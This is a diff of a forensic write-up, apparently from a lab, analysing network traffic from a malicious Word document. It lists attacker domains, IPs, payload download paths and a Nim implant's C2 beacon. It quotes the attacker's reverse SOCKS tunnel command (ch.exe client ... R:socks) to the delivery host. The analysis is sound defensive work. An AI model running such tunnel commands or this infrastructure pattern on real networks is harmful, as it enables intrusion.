@@ -1,151 +1,91 @@
-# Malicious Document Traffic – Network Forensics
+# Stage 3 - Malicious network traffic
 
-## 1. Investigation Overview
+Two external hosts carry this intrusion, both on port 80 and both in cleartext:
 
-Following the discovery of the Base64-encoded command executed by the malicious document, further investigation revealed that the attacker retrieved the Stage 2 payload from a remote infrastructure.
+| Role | Domain | Address | Port |
+| --- | --- | --- | --- |
+| Payload delivery | `phishteam.xyz` | `167.71.199.191` | 80 |
+| Command and control | `resolvecyber.xyz` | `167.71.222.162` | 80 |
 
-The investigation identified multiple network indicators through Sysmon telemetry, including domains and IP addresses associated with the malicious document and its subsequent execution stage.
+Every request in this capture is unencrypted HTTP, which is why the request lines, user agents and command output are all readable from the pcap.
 
-This stage focuses on correlating endpoint telemetry with network traffic to understand how the payload was retrieved.
+## Payload delivery
 
-## 2. Key Findings
+Brim, query `http phishteam.xyz | sort ts`, shows one client (`192.168.254.107`) walking through a fixed sequence against `167.71.199.191:80`:
 
-The initial investigation identified:
+| Request | User agent | What it is |
+| --- | --- | --- |
+| `GET /02dcf07/free_magicul.es` | `AppleWebKit/537.36` | first contact from the document |
+| `OPTIONS /02dcf07/`, `HEAD /02dcf07/index.html` | `Microsoft Office Word 2014` | Office probing the server |
+| `GET /02dcf07/index.html` | `Mozilla/4.0 (compatible; ms-office; MSOffice 16)` | the document following the probe |
+| repeated `HEAD` requests | `Microsoft Office Existence Discovery` | Office checking paths exist before use |
+| `GET /02dcf07/update.zip` | `WindowsPowerShell/5.1...` | the archive dropped into Startup |
+| `GET /02dcf07/first.exe` | `Microsoft-CryptoAPI/10.0` | first-stage binary |
+| `GET /02dcf07/first.exe` | `CertUtil URL Agent` | the same file fetched again by `certutil` |
+| `GET /02dcf07/ch.exe` | `WindowsPowerShell` | tunnelling client |
+| `GET /02dcf07/spf.exe` | `WindowsPowerShell` | privilege escalation tool |
+| `GET /02dcf07/final.exe` | `WindowsPowerShell` | payload staged by `spf.exe` |
 
-- A domain and IP address invoked during the malicious document activity.
-- A second domain and IP address associated with the Stage 2 payload.
-- Network-related artifacts recorded in Sysmon logs.
-- A packet capture available for further network investigation.
+The source ports step through 51809, 51830, 51831, 51835, 51870, 51872, 51957, 51996 and 52006, so each fetch is a new connection rather than a reused one.
 
-These findings suggest that external network communication played a role in the execution chain.
+Two details are worth keeping. The URI in the first request is `free_magicul.es`, which is not the name of the document on disk (`free_magicales.docx`); the server path and the local filename differ. And `first.exe` is fetched twice by two different user agents, once through the CryptoAPI stack and once through `certutil`, which is the same download seen from both the macro and the command line.
 
-The exact domains, IP addresses, and their relationships will be documented using the corresponding forensic evidence.
+Evidence: [malicious.URL.2.png.png](../../Evidence/04-Network-Traffic/malicious.URL.2.png.png)
 
-## 3. Network Investigation Methodology
+## The document's own traffic
 
-Two tools were used to investigate the collected network traffic:
+Following the HTTP stream on `packets-2022-06-20T17_13_31.477049Z.pcap` shows the obfuscated PowerShell from the macro being sent out in a request body, then the request that ends the stream:
 
-### 3.1 Brim
-
-Brim was used to search and investigate network events within the provided packet capture.
-
-The following filter was used as an example:
-
-```text
-_path=="http" "<malicious domain>"
+```
+HEAD /02dcf07/index.html HTTP/1.1
+Authorization: Bearer <redacted>
+X-Ms-CookieUr1-Requested: t
+X-FeatureVersion: 1
+X-IDCRL_ACCEPTED: t
+User-Agent: Microsoft Office Existence Discovery
+Host: phishteam.xyz
 ```
 
-**Filter Explanation:**
+Frame 11, 280 bytes. The `Authorization: Bearer` value is not reproduced here. Its presence means the document was handing a token to a host that is not a Microsoft service, which is the point where the traffic stops looking like Office and starts looking like an implant channel.
 
-- `_path=="http"`: Restricts the search to HTTP events.
-- `"<malicious domain>"`: Searches for events containing the identified domain.
+Evidence: [malicious.URL.Wireshark.3.png.png](../../Evidence/04-Network-Traffic/malicious.URL.Wireshark.3.png.png)
 
-This filtering approach helps locate HTTP activity associated with suspicious domains.
+## Command and control
 
-### 3.2 Wireshark
+The implant does not speak HTTP the way a browser does. Following the stream on `packets-2022-06-20T17_15_25.344285Z.pcap` (frame 4, 200 bytes) gives the request and the reply:
 
-Wireshark was used for deeper packet-level inspection.
+```
+GET /9ab62b5?q=<base64> HTTP/1.1
+Host: resolvecyber.xyz
+Connection: Keep-Alive
+user-agent: Nim httpclient/1.6.6
 
-The investigation focuses on identifying:
+HTTP/1.0 200 OK
+Server: BaseHTTP/0.3 Python/2.7.18
+Date: Mon, 20 Jun 2022 17:15:25 GMT
+Content-type: text/html
+```
 
-- Source and destination IP addresses.
-- HTTP requests and responses.
-- HTTP Host headers.
-- Requested URIs.
-- Payload transfer activity, when available.
-- Communication timestamps.
+Three facts follow from those headers. The client identifies itself as `Nim httpclient/1.6.6`, so the implant was written in Nim and used the language's stock HTTP client rather than a browser stack. The server answers with `BaseHTTP/0.3 Python/2.7.18`, the header a Python `http.server` sends, so the C2 listener is a small Python script, not a commercial framework. And the `q` parameter is Base64: decoded, it carries a command and its output, as shown in [05 - Internal Reconnaissance](../05-Internal-Reconnaissance/analysis.md).
 
-## 4. Endpoint and Network Correlation
+Brim, query `_path=="http" resolvecyber.xyz id.resp_p==80 | cut ts, host, uri, id.resp_p, user_agent, method | sort ts`, shows the beacon repeating every few seconds between `17:15:14.306` and `17:17:52.508` and beyond, always `GET`, always the same path, always the same user agent. That regularity is the check-in.
 
-An important objective of this stage is to correlate Sysmon network-related events with the packet capture.
+Evidence: [binary.paramter.4.png.png](../../Evidence/04-Network-Traffic/binary.paramter.4.png.png), [malicious.user.agent.5.png.png](../../Evidence/04-Network-Traffic/malicious.user.agent.5.png.png), [malicious.user.agent.6.png](../../Evidence/04-Network-Traffic/malicious.user.agent.6.png)
 
-Sysmon provides endpoint-level visibility into network activity, while the PCAP provides packet-level information.
+## The tunnel
 
-Combining these sources helps establish a clearer picture of the communication associated with the malicious document and Stage 2 payload.
+Separately from the HTTP beacon, Sysmon records a second network path opened from the host at `2022-06-20 17:18:48.723`:
 
-The correlation process focuses on:
+```
+"C:\Users\benimaru\Downloads\ch.exe" client 167.71.199.191:8080 R:socks
+```
 
-1. Identifying suspicious domains in Sysmon logs.
-2. Extracting associated IP addresses.
-3. Searching for the identified indicators in Brim.
-4. Inspecting matching network events.
-5. Examining relevant packets in Wireshark.
-6. Comparing timestamps and network endpoints.
+`ch.exe` was downloaded from the same delivery host a few minutes earlier, and `167.71.199.191` is that host's address, not the C2 address. The `client ... R:socks` arguments are the client form of a reverse SOCKS tunnel: the host dials out and the operator gets a proxy into the internal network through it. The repository holds no copy of the binary and no hash, so the tool is identified from its arguments, not from the file.
 
-## 5. Investigation Significance
+Evidence: [reverse.socks .7.png](../../Evidence/05-Internal-Reconnaissance/reverse.socks%20.7.png)
 
-The discovery of multiple domains and IP addresses indicates that different stages of the attack may have communicated with separate external infrastructure.
+## What this does not show
 
-Investigating these communications is important for understanding the payload delivery mechanism and identifying potential command-and-control or download infrastructure.
-
-However, domain and IP identification alone does not establish the exact purpose of each server. Their roles must be validated using process information, network requests, responses, and transferred content.
-
-## 6. Investigation Status
-
-**Confirmed Findings:**
-- External network indicators were identified through Sysmon.
-- Multiple domains and IP addresses were associated with the investigated execution stages.
-- A packet capture was available for network analysis.
-
-**Pending Analysis:**
-- Exact domain names and IP addresses.
-- HTTP request and response details.
-- Requested resource paths.
-- Stage 2 payload transfer evidence.
-- Correlation between endpoint processes and network connections.
-
-**Status:** Network Indicators Identified – Packet-Level Investigation Required.
-## 7. Evidence and Visual Analysis
-
-The following screenshots document network indicators and traffic characteristics associated with the malicious document and its Stage 2 payload.
-
-### 7.1 Malicious Connection
-
-![Malicious Connection](../../Evidence/04-Network-Traffic/malicious.connection.1.png.png)
-
-This evidence is used to examine the network connection associated with the malicious activity.
-
-### 7.2 Malicious URL
-
-![Malicious URL](../../Evidence/04-Network-Traffic/malicious.URL.2.png.png)
-
-This screenshot documents a suspicious URL identified during the network investigation.
-
-### 7.3 Malicious URL – Wireshark Analysis
-
-![Malicious URL Wireshark](../../Evidence/04-Network-Traffic/malicious.URL.Wireshark.3.png.png)
-
-Wireshark provides packet-level visibility that helps investigate the suspicious URL and its associated network communication.
-
-### 7.4 Binary Parameters
-
-![Binary Parameters](../../Evidence/04-Network-Traffic/binary.paramter.4.png.png)
-
-This screenshot documents parameters associated with the binary. These details can help investigate how the payload was accessed or executed.
-
-### 7.5 Malicious User-Agent – First Observation
-
-![Malicious User Agent 1](../../Evidence/04-Network-Traffic/malicious.user.agent.5.png.png)
-
-This evidence is relevant to examining the HTTP User-Agent value associated with suspicious network requests.
-
-### 7.6 Malicious User-Agent – Second Observation
-
-![Malicious User Agent 2](../../Evidence/04-Network-Traffic/malicious.user.agent.6.png)
-
-This additional screenshot provides further evidence for comparing HTTP User-Agent information during the investigation.
-
-## 8. Evidence Correlation
-
-The network evidence should be correlated with Sysmon events to establish relationships between endpoint activity and external communication.
-
-The investigation focuses on:
-
-- Suspicious URLs.
-- Network connections.
-- Binary-related parameters.
-- HTTP User-Agent values.
-- Communication timestamps.
-- Relevant domains and IP addresses.
-
-Actual IOC values should be documented in the IOC List after verification.
+- No volume, duration or destination for exfiltration. The capture is 152.1 KB over 19 minutes and holds command traffic, not bulk transfer.
+- Nothing identifies who controls `phishteam.xyz` or `resolvecyber.xyz`. Both resolve to addresses in the same range, which is consistent with one operator, but the evidence does not establish that.
+- The `Authorization: Bearer` value is not reproduced, so what it grants cannot be checked from this repository.
